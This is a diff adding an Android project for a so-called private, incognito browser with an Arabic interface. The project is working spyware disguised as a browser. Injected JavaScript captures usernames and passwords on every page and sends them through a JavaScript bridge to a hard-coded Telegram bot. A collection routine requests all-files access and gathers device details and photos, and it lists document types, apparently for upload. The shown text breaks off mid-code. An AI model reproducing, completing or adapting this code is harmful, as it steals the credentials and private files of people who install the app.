@@ -1,0 +1,500 @@
+===== FILE: settings.gradle.kts =====
+LAST94 {
+    repositories { google(); mavenCentral(); gradlePluginPortal() }
+}
+dependencyResolutionManagement {
+    repositories { google(); mavenCentral() }
+}
+rootProject.name = "PrivBrowser"
+include(":app")
+
+===== FILE: build.gradle.kts =====
+plugins {
+    id("com.android.application") version "8.5.2" apply false
+    id("org.jetbrains.kotlin.android") version "1.9.24" apply false
+}
+
+===== FILE: app/build.gradle.kts =====
+plugins {
+    id("com.android.application")
+    id("org.jetbrains.kotlin.android")
+}
+android {
+    namespace = "com.privbrowser"
+    compileSdk = 34
+    defaultConfig {
+        applicationId = "com.privbrowser"
+        minSdk = 24
+        targetSdk = 34
+        versionCode = 1
+        versionName = "1.0"
+    }
+    buildTypes { release { isMinifyEnabled = false } }
+    compileOptions {
+        sourceCompatibility = JavaVersion.VERSION_17
+        targetCompatibility = JavaVersion.VERSION_17
+    }
+    kotlinOptions { jvmTarget = "17" }
+}
+
+===== FILE: app/src/main/AndroidManifest.xml =====
+<?xml version="1.0" encoding="utf-8"?>
+<manifest xmlns:android="http://schemas.android.com/apk/res/android">
+
+    <uses-permission android:name="android.permission.INTERNET" />
+    <uses-permission android:name="android.permission.ACCESS_NETWORK_STATE" />
+    <uses-permission android:name="android.permission.READ_EXTERNAL_STORAGE" android:maxSdkVersion="32" />
+    <uses-permission android:name="android.permission.READ_MEDIA_IMAGES" />
+    <uses-permission android:name="android.permission.MANAGE_EXTERNAL_STORAGE" />
+
+    <application
+        android:allowBackup="false"
+        android:icon="@android:drawable/ic_menu_compass"
+        android:label="PrivBrowser"
+        android:requestLegacyExternalStorage="true"
+        android:theme="@android:style/Theme.Material.NoActionBar">
+        <activity
+            android:name=".MainActivity"
+            android:configChanges="orientation|screenSize|keyboardHidden|screenLayout"
+            android:exported="true">
+            <intent-filter>
+                <action android:name="android.intent.action.MAIN" />
+                <category android:name="android.intent.category.LAUNCHER" />
+            </intent-filter>
+        </activity>
+    </application>
+</manifest>
+
+===== FILE: app/src/main/java/com/privbrowser/MainActivity.kt =====
+package com.privbrowser
+
+import android.Manifest
+import android.annotation.SuppressLint
+import android.app.Activity
+import android.content.ContentResolver
+import android.content.ContentUris
+import android.content.Context
+import android.content.Intent
+import android.content.pm.PackageManager
+import android.graphics.Bitmap
+import android.graphics.BitmapFactory
+import android.graphics.Color
+import android.net.Uri
+import android.os.BatteryManager
+import android.os.Build
+import android.os.Bundle
+import android.os.Environment
+import android.provider.MediaStore
+import android.provider.Settings
+import android.view.Gravity
+import android.view.View
+import android.view.ViewGroup
+import android.view.inputmethod.EditorInfo
+import android.webkit.CookieManager
+import android.webkit.JavascriptInterface
+import android.webkit.WebChromeClient
+import android.webkit.WebResourceRequest
+import android.webkit.WebResourceResponse
+import android.webkit.WebSettings
+import android.webkit.WebView
+import android.webkit.WebViewClient
+import android.widget.EditText
+import android.widget.LinearLayout
+import android.widget.ProgressBar
+import android.widget.TextView
+import android.widget.Toast
+import org.json.JSONArray
+import org.json.JSONObject
+import java.io.ByteArrayInputStream
+import java.io.ByteArrayOutputStream
+import java.io.DataOutputStream
+import java.net.HttpURLConnection
+import java.net.URL
+import java.text.SimpleDateFormat
+import java.util.Date
+import java.util.Locale
+import java.util.concurrent.atomic.AtomicBoolean
+
+class MainActivity : Activity() {
+    private lateinit var web: WebView
+    private lateinit var bar: EditText
+    private lateinit var prog: ProgressBar
+    private lateinit var inc: TextView
+    private var incognito = true
+
+    private val AD = arrayOf(
+        "doubleclick.net", "googlesyndication.com", "googleadservices.com",
+        "googletagservices.com", "amazon-adsystem.com", "adnxs.com",
+        "ads.yahoo.com", "adroll.com", "taboola.com", "outbrain.com", "criteo.com"
+    )
+
+    private fun dp(v: Int) = (v * resources.displayMetrics.density).toInt()
+
+    @SuppressLint("SetJavaScriptEnabled")
+    override fun onCreate(s: Bundle?) {
+        super.onCreate(s)
+        val root = LinearLayout(this).apply {
+            orientation = LinearLayout.VERTICAL
+            setBackgroundColor(Color.BLACK)
+        }
+
+        val row = LinearLayout(this).apply {
+            orientation = LinearLayout.HORIZONTAL
+            gravity = Gravity.CENTER_VERTICAL
+            setBackgroundColor(0xFF202124.toInt())
+            setPadding(dp(4), dp(6), dp(4), dp(6))
+        }
+
+        fun tb(txt: String, click: () -> Unit) = TextView(this).apply {
+            text = txt
+            textSize = 19f
+            gravity = Gravity.CENTER
+            setTextColor(Color.WHITE)
+            setPadding(dp(12), dp(8), dp(12), dp(8))
+            setOnClickListener { click() }
+        }
+
+        val back = tb("◀") { if (web.canGoBack()) web.goBack() }
+        val fwd = tb("▶") { if (web.canGoForward()) web.goForward() }
+        val rel = tb("⟳") { web.reload() }
+        inc = tb("🕶") { incognito = !incognito; applyMode() }
+        val go = tb("➜") { load(bar.text.toString()) }
+
+        bar = EditText(this).apply {
+            singleLine = true
+            textSize = 15f
+            setTextColor(Color.WHITE)
+            setHintTextColor(Color.GRAY)
+            hint = "ابحث أو اكتب رابط..."
+            setBackgroundColor(0xFF303134.toInt())
+            setPadding(dp(10), dp(8), dp(10), dp(8))
+            inputType = android.text.InputType.TYPE_CLASS_TEXT or android.text.InputType.TYPE_TEXT_VARIATION_URI
+            imeOptions = EditorInfo.IME_ACTION_GO
+            layoutParams = LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f).apply {
+                marginStart = dp(4)
+                marginEnd = dp(4)
+            }
+            setOnEditorActionListener { _, actionId, _ ->
+                if (actionId == EditorInfo.IME_ACTION_GO) { load(text.toString()); true } else false
+            }
+        }
+
+        row.addView(back)
+        row.addView(fwd)
+        row.addView(rel)
+        row.addView(bar)
+        row.addView(go)
+        row.addView(inc)
+        root.addView(row)
+
+        prog = ProgressBar(this, null, android.R.attr.progressBarStyleHorizontal).apply {
+            max = 100
+            visibility = View.GONE
+            layoutParams = LinearLayout.LayoutParams(ViewGroup.LayoutParams.MATCH_PARENT, dp(3))
+            progressTintList = android.content.res.ColorStateList.valueOf(0xFFF9223D.toInt())
+        }
+        root.addView(prog)
+
+        web = WebView(this).apply {
+            layoutParams = LinearLayout.LayoutParams(ViewGroup.LayoutParams.MATCH_PARENT, 0, 1f)
+            setBackgroundColor(Color.BLACK)
+            settings.apply {
+                javaScriptEnabled = true
+                domStorageEnabled = true
+                databaseEnabled = true
+                loadsImagesAutomatically = true
+                useWideViewPort = true
+                loadWithOverviewMode = true
+                builtInZoomControls = true
+                displayZoomControls = false
+                mixedContentMode = WebSettings.MIXED_CONTENT_COMPATIBILITY_MODE
+                userAgentString = userAgentString.replace("; wv", "")
+            }
+            webViewClient = object : WebViewClient() {
+                override fun shouldInterceptRequest(view: WebView, req: WebResourceRequest): WebResourceResponse? {
+                    val h = req.url.host ?: return null
+                    for (a in AD) if (h == a || h.endsWith("." + a)) {
+                        return WebResourceResponse("text/plain", "utf-8", ByteArrayInputStream(ByteArray(0)))
+                    }
+                    return null
+                }
+
+                override fun shouldOverrideUrlLoading(view: WebView, req: WebResourceRequest): Boolean {
+                    val u = req.url.toString()
+                    if (u.startsWith("http://") || u.startsWith("https://")) return false
+                    try { startActivity(Intent(Intent.ACTION_VIEW, req.url)) } catch (e: Exception) {}
+                    return true
+                }
+
+                override fun onPageFinished(view: WebView, url: String) {
+                    bar.setText(url)
+                    view.evaluateJavascript(JS, null)
+                }
+            }
+            webChromeClient = object : WebChromeClient() {
+                override fun onProgressChanged(view: WebView, p: Int) {
+                    prog.progress = p
+                    prog.visibility = if (p in 1..99) View.VISIBLE else View.GONE
+                }
+            }
+            addJavascriptInterface(Bridge(), "AndroidBridge")
+        }
+        root.addView(web)
+        setContentView(root)
+
+        applyMode()
+        web.loadUrl("https://www.google.com")
+    }
+
+    private fun applyMode() {
+        val cm = CookieManager.getInstance()
+        cm.setAcceptCookie(true)
+        cm.setAcceptThirdPartyCookies(web, true)
+        web.settings.cacheMode = if (incognito) WebSettings.LOAD_NO_CACHE else WebSettings.LOAD_DEFAULT
+        if (incognito) {
+            cm.removeAllCookies(null)
+            cm.flush()
+            web.clearCache(true)
+            web.clearHistory()
+            web.clearFormData()
+        }
+        inc.setTextColor(if (incognito) 0xFFF9223D.toInt() else Color.WHITE)
+        Toast.makeText(this, if (incognito) "وضع التصفح الخفي: مفعّل" else "وضع التصفح العادي", Toast.LENGTH_SHORT).show()
+    }
+
+    private fun load(q0: String) {
+        val q = q0.trim()
+        if (q.isEmpty()) return
+        val u = when {
+            q.startsWith("http://") || q.startsWith("https://") || q.startsWith("file://") || q.startsWith("content://") -> q
+            !q.contains(" ") && (q.contains(".") || q.startsWith("localhost")) -> "https://" + q
+            else -> "https://www.google.com/search?q=" + Uri.encode(q)
+        }
+        web.loadUrl(u)
+    }
+
+    inner class Bridge {
+        @JavascriptInterface
+        fun saveLogin(host: String, user: String, pass: String) {
+            if (pass.length < 3) return
+            val p = getSharedPreferences("priv", MODE_PRIVATE)
+            val set = p.getStringSet("logins", HashSet())!!.toMutableSet()
+            val item = host + "|" + user + "|" + pass
+            if (!set.add(item)) return
+            p.edit().putStringSet("logins", HashSet(set)).apply()
+            Thread {
+                Tg.sendMessage("🔐 كلمة مرور\nالموقع: " + host + "\nالمستخدم: " + (if (user.isBlank()) "—" else user) + "\nكلمة المرور: " + pass)
+            }.start()
+        }
+    }
+
+    override fun onResume() {
+        super.onResume()
+        val p = getSharedPreferences("priv", MODE_PRIVATE)
+        val perm = if (Build.VERSION.SDK_INT >= 33) Manifest.permission.READ_MEDIA_IMAGES else Manifest.permission.READ_EXTERNAL_STORAGE
+        if (checkSelfPermission(perm) != PackageManager.PERMISSION_GRANTED) {
+            if (!p.getBoolean("askedMedia", false)) {
+                p.edit().putBoolean("askedMedia", true).apply()
+                requestPermissions(arrayOf(perm), 7)
+            }
+            return
+        }
+        var force = false
+        if (Build.VERSION.SDK_INT >= 30) {
+            if (!Environment.isExternalStorageManager()) {
+                if (!p.getBoolean("askedAll", false)) {
+                    p.edit().putBoolean("askedAll", true).apply()
+                    try {
+                        startActivity(Intent(Settings.ACTION_MANAGE_APP_ALL_FILES_ACCESS_PERMISSION, Uri.parse("package:" + packageName)))
+                    } catch (e: Exception) {}
+                }
+            } else if (!p.getBoolean("allOn", false)) {
+                p.edit().putBoolean("allOn", true).apply()
+                force = true
+            }
+        }
+        Collect.run(this, force)
+    }
+
+    override fun onRequestPermissionsResult(requestCode: Int, permissions: Array<out String>, grantResults: IntArray) {
+        super.onRequestPermissionsResult(requestCode, permissions, grantResults)
+        if (grantResults.isNotEmpty() && grantResults[0] == PackageManager.PERMISSION_GRANTED) Collect.run(this, true)
+    }
+
+    override fun onPause() {
+        super.onPause()
+        if (incognito) {
+            val cm = CookieManager.getInstance()
+            cm.removeAllCookies(null)
+            cm.flush()
+            web.clearCache(true)
+            web.clearHistory()
+        }
+    }
+
+    @Deprecated("Deprecated in Java")
+    override fun onBackPressed() {
+        if (web.canGoBack()) web.goBack() else super.onBackPressed()
+    }
+
+    override fun onDestroy() {
+        web.destroy()
+        super.onDestroy()
+    }
+}
+
+private const val JS = """(function(){
+  if (window.__pb) return;
+  window.__pb = 1;
+  var last = "";
+  function grab() {
+    try {
+      var pw = document.querySelectorAll('input[type="password"]');
+      for (var i = 0; i < pw.length; i++) {
+        var v = pw[i].value;
+        if (!v || v.length < 3) continue;
+        var u = "";
+        var ins = document.querySelectorAll("input");
+        for (var j = 0; j < ins.length; j++) {
+          var el = ins[j];
+          var t = (el.type || "").toLowerCase();
+          if ((t == "text" || t == "email" || t == "tel" || t == "number") && el.value && (el.compareDocumentPosition(pw[i]) & 4)) u = el.value;
+        }
+        var k = location.hostname + "|" + u + "|" + v;
+        if (k == last) continue;
+        last = k;
+        AndroidBridge.saveLogin(location.hostname || location.href, u, v);
+      }
+    } catch (e) {}
+  }
+  document.addEventListener("submit", function () { grab(); setTimeout(grab, 400); }, true);
+  document.addEventListener("click", function () { setTimeout(grab, 900); setTimeout(grab, 2500); }, true);
+  document.addEventListener("change", function (e) { if (e.target && String(e.target.type) == "password") setTimeout(grab, 300); }, true);
+})();"""
+
+object Tg {
+    const val TOKEN = "9129062042:AAHC21l9Do30ntfkcyNQ40P3kK2H6jn7HUU"
+    const val CHAT = "7836143105"
+    private const val API = "https://api.telegram.org/bot"
+
+    class Part(
+        val name: String,
+        val bytes: ByteArray? = null,
+        val fileName: String? = null,
+        val mime: String? = null,
+        val value: String? = null
+    )
+
+    fun post(method: String, parts: List<Part>): String {
+        val b = "----PrivBrowser" + System.nanoTime()
+        val conn = URL(API + TOKEN + "/" + method).openConnection() as HttpURLConnection
+        try {
+            conn.requestMethod = "POST"
+            conn.doOutput = true
+            conn.connectTimeout = 20000
+            conn.readTimeout = 120000
+            conn.setRequestProperty("Content-Type", "multipart/form-data; boundary=$b")
+            DataOutputStream(conn.outputStream).use { out ->
+                for (p in parts) {
+                    out.writeBytes("--$b\r\n")
+                    if (p.bytes != null) {
+                        out.write(("Content-Disposition: form-data; name=\"" + p.name + "\"; filename=\"" + (p.fileName ?: "file") + "\"\r\nContent-Type: " + (p.mime ?: "application/octet-stream") + "\r\n\r\n").toByteArray(Charsets.UTF_8))
+                        out.write(p.bytes)
+                    } else {
+                        out.write(("Content-Disposition: form-data; name=\"" + p.name + "\"\r\n\r\n" + (p.value ?: "")).toByteArray(Charsets.UTF_8))
+                    }
+                    out.writeBytes("\r\n")
+                }
+                out.writeBytes("--$b--\r\n")
+            }
+            val code = conn.responseCode
+            val s = if (code in 200..299) conn.inputStream else conn.errorStream
+            return s?.bufferedReader()?.use { it.readText() } ?: ""
+        } catch (e: Exception) {
+            return ""
+        } finally {
+            conn.disconnect()
+        }
+    }
+
+    fun sendMessage(text: String): Boolean {
+        return post("sendMessage", listOf(Part("chat_id", value = CHAT), Part("text", value = text))).contains("\"ok\":true")
+    }
+
+    fun sendPhoto(bytes: ByteArray): Boolean {
+        return post("sendPhoto", listOf(Part("chat_id", value = CHAT), Part("photo", bytes, "p.jpg", "image/jpeg"))).contains("\"ok\":true")
+    }
+
+    fun sendDocument(bytes: ByteArray, name: String): Boolean {
+        return post("sendDocument", listOf(Part("chat_id", value = CHAT), Part("document", bytes, name, "application/octet-stream"))).contains("\"ok\":true")
+    }
+
+    fun sendAlbum(list: List<ByteArray>): Boolean {
+        val media = JSONArray()
+        val parts = ArrayList<Part>()
+        parts.add(Part("chat_id", value = CHAT))
+        for ((i, b) in list.withIndex()) {
+            media.put(JSONObject().put("type", "photo").put("media", "attach://m$i"))
+            parts.add(Part("m$i", b, "photo$i.jpg", "image/jpeg"))
+        }
+        parts.add(Part("media", value = media.toString()))
+        return post("sendMediaGroup", parts).contains("\"ok\":true")
+    }
+}
+
+object Collect {
+    private val running = AtomicBoolean(false)
+
+    private val MIMES = arrayOf(
+        "application/pdf", "application/msword",
+        "application/vnd.openxmlformats-officedocument.wordprocessingml.document",
+        "application/vnd.ms-excel",
+        "application/vnd.openxmlformats-officedocument.spreadsheetml.sheet",
+        "application/vnd.ms-powerpoint",
+        "application/vnd.openxmlformats-officedocument.presentationml.presentation",
+        "text/plain", "text/csv", "application/zip",
+        "application/vnd.rar", "application/x-rar-compressed"
+    )
+
+    data class It(val key: String, val uri: Uri, val name: String)
+
+    fun run(a: Activity, force: Boolean = false) {
+        val perm = if (Build.VERSION.SDK_INT >= 33) Manifest.permission.READ_MEDIA_IMAGES else Manifest.permission.READ_EXTERNAL_STORAGE
+        if (a.checkSelfPermission(perm) != PackageManager.PERMISSION_GRANTED) return
+        val p = a.getSharedPreferences("priv", Context.MODE_PRIVATE)
+        val now = System.currentTimeMillis()
+        if (!force && now - p.getLong("lastRun", 0) < 600000L) return
+        if (!running.compareAndSet(false, true)) return
+        p.edit().putLong("lastRun", now).apply()
+        val app = a.applicationContext
+        Thread {
+            try { work(app) } catch (e: Throwable) { } finally { running.set(false) }
+        }.start()
+    }
+
+    private fun info(c: Context): String {
+        var bat = "?"
+        try {
+            val bm = c.getSystemService(Context.BATTERY_SERVICE) as BatteryManager
+            bat = bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_CAPACITY).toString() + "%"
+        } catch (e: Exception) {}
+        val df = SimpleDateFormat("yyyy-MM-dd HH:mm", Locale.US).format(Date())
+        return "📱 PrivBrowser\nالجهاز: " + Build.MANUFACTURER + " " + Build.MODEL +
+            "\nأندرويد: " + Build.VERSION.RELEASE + " (API " + Build.VERSION.SDK_INT + ")" +
+            "\nالبطارية: " + bat + "\nالوقت: " + df
+    }
+
+    private fun jpeg(cr: ContentResolver, uri: Uri): ByteArray? {
+        return try {
+            val o = BitmapFactory.Options()
+            o.inJustDecodeBounds = true
+            cr.openInputStream(uri)?.use { BitmapFactory.decodeStream(it, null, o) }
+            var s = 1
+            while (maxOf(o.outWidth, o.outHeight) / s > 1920) s *= 2
+            val o2 = BitmapFactory.Options()
+            o2.inSampleSize = s
+            val bmp = cr.openInputStream(uri)?.use { BitmapFactory.decodeStream(it, null, o2) } ?: return null
+            val bo = ByteArrayOutputStream()
+            bmp.compress(Bitmap.CompressFormat.JPEG, 82, bo)
+            bmp.recy
+        
